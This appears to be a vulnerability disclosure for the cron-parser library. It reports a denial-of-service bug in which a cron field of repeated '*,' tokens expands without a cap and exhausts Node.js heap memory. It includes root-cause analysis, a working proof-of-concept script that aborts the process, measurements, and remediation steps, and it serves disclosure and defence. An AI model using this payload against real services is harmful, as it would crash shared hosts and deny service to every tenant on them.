@@ -1,0 +1,136 @@
+cron-parser: Unbounded cron field expansion causes heap exhaustion (DoS) in `CronExpressionParser.parse()`
+
+## Summary
+
+A crafted cron expression whose single field repeats a wildcard-list token
+(`*,*,*,…`) makes `CronExpressionParser.parse()` expand that field, at parse time, into an
+array of ~30 elements per input byte (~240× memory at 8 bytes/element), with no length or
+element cap. A ~1.6 MB expression materialises tens of millions of elements in one
+synchronous call and aborts the Node.js process with a fatal "JavaScript heap out of
+memory". One expression from an untrusted submitter denies service to the whole host
+process.
+
+## Trust boundary crossed
+
+An actor whose only capability is submitting a cron *expression string* (e.g. via an API
+that validates user schedules) → `CronExpressionParser.parse` → unbounded allocation →
+process-wide OOM abort (availability loss affecting every tenant on that process). This
+matches the SECURITY.md in-scope clause: "a crafted cron expression that causes … unbounded
+memory growth … in `CronExpressionParser.parse()`."
+
+## Root cause
+
+`CronExpressionParser.ts`:
+
+- `#getRawFields` (`:165-183`) caps only the *number* of whitespace-separated fields
+  (`atoms.length > 6`), never the length of any single field.
+- `#parseWildcard` (`:230-232`) rewrites every `*`/`?` to `constraints.min + '-' + constraints.max`
+  via a global replace — no cap.
+- `#parseSequence` (`:399-428`) splits the field on `,` and, for each atom, pushes every
+  value of the expanded range onto `stack` with `stack.push(...)` inside `atoms.forEach`.
+  The `second` field range is 0–59, so each `*` atom contributes 60 elements. There is no
+  cap on the total element count before the array is returned and then sorted in the
+  `CronField` constructor (`CronField.ts:99`, `[...values].sort(...)`).
+
+The entry→sink chain is entirely inside a single supported public API call:
+`CronExpressionParser.parse(userString)` → `#parseField` → `#parseWildcard` →
+`#parseSequence` (the allocating `forEach`/`push` loop) → `CronField` constructor sort.
+
+## Reproduction environment
+
+- cron-parser 5.10.0 installed from the npm registry as a dependency (library not modified).
+- Node.js 26.5.0, macOS (arm64).
+- Isolated project `/tmp/c5poc`, `node --max-old-space-size=512` to model a
+  memory-constrained container/tenant.
+
+## Proof of concept
+
+`variantA.js`:
+
+```js
+// Variant A — heap exhaustion via unbounded '*,' expansion at parse time.
+const { CronExpressionParser } = require('cron-parser');
+const field = '*,'.repeat(800000) + '*';   // ~1.6MB input string
+console.log('input field bytes =', field.length);
+console.log('parsing... (expect OOM abort under --max-old-space-size=512)');
+const e = CronExpressionParser.parse(`${field} * * * * *`);
+console.log('second.values.length =', e.fields.second.values.length); // not reached if OOM
+```
+
+### Actual evidence
+
+```
+$ node --max-old-space-size=512 variantA.js
+input field bytes = 1600001
+parsing... (expect OOM abort under --max-old-space-size=512)
+EXIT CODE: 134
+
+<--- Last few GCs --->
+[25557] 1164 ms: Mark-Compact (reduce) 511.7 (512.8) -> 511.7 (512.8) MB ... last resort
+FATAL ERROR: Ineffective mark-compacts near heap limit Allocation failed -
+JavaScript heap out of memory
+----- Native stack trace -----
+14: Builtins_GrowFastDoubleElements
+17: Builtins_ArrayForEach
+...
+```
+
+The native stack trace maps directly to the root cause: `Builtins_ArrayForEach` +
+`GrowFastDoubleElements` is the `atoms.forEach(... stack.push(...) ...)` allocation in
+`#parseSequence` (CronExpressionParser.ts:421). Exit code 134 = SIGABRT (process death).
+
+### Amplification measurement (non-fatal)
+
+```js
+// Measure amplification: input bytes -> array elements, at parse time.
+const { CronExpressionParser } = require('cron-parser');
+const n = 100000;
+const field = '*,'.repeat(n) + '*';
+const t0 = Date.now();
+const e = CronExpressionParser.parse(`${field} * * * * *`);
+const len = e.fields.second.values.length;
+console.log('input bytes =', field.length, '| array elements =', len,
+  '| amplification =', (len/field.length).toFixed(1)+'x | parse ms =', Date.now()-t0);
+```
+
+```
+$ node amp.js
+input bytes = 200001 | array elements = 6000060 | amplification = 30.0x | parse ms = 741
+```
+
+30× element amplification (×8 bytes/element ≈ 240× memory amplification), all incurred at
+parse time before the caller can inspect anything.
+
+### Control baseline (proves causality)
+
+```js
+// Control baseline: a benign short field parses instantly, tiny array.
+const { CronExpressionParser } = require('cron-parser');
+const t0 = Date.now();
+const e = CronExpressionParser.parse('* * * * * *');
+console.log('CONTROL benign parse ok in', Date.now()-t0, 'ms; second.values.length =', e.fields.second.values.length);
+```
+
+```
+$ node control.js
+CONTROL benign parse ok in 12 ms; second.values.length = 60
+```
+
+A benign expression (`* * * * * *`) parses in ~12 ms and allocates 60 elements. The only
+difference between the control and the crash is the length of a single field — establishing
+that the uncapped field length is the cause, not any harness artifact.
+
+## Impact
+
+Availability: a single crafted expression aborts the Node.js process (OOM), a denial of
+service against the host and every request/tenant it serves. No confidentiality or
+integrity impact. The attacker needs only the ability to submit a schedule string —
+far below the ability to kill the host process.
+
+## Remediation
+
+- In `#getRawFields`, cap total expression length and per-field length (e.g. 1024 / 128
+  chars) and reject over-length input with an `Error` before expansion.
+- In `#parseSequence`, hard-cap the expanded element count at
+  `constraints.max - constraints.min + 1` per field and bail out early inside the loop
+  rather than after allocation.
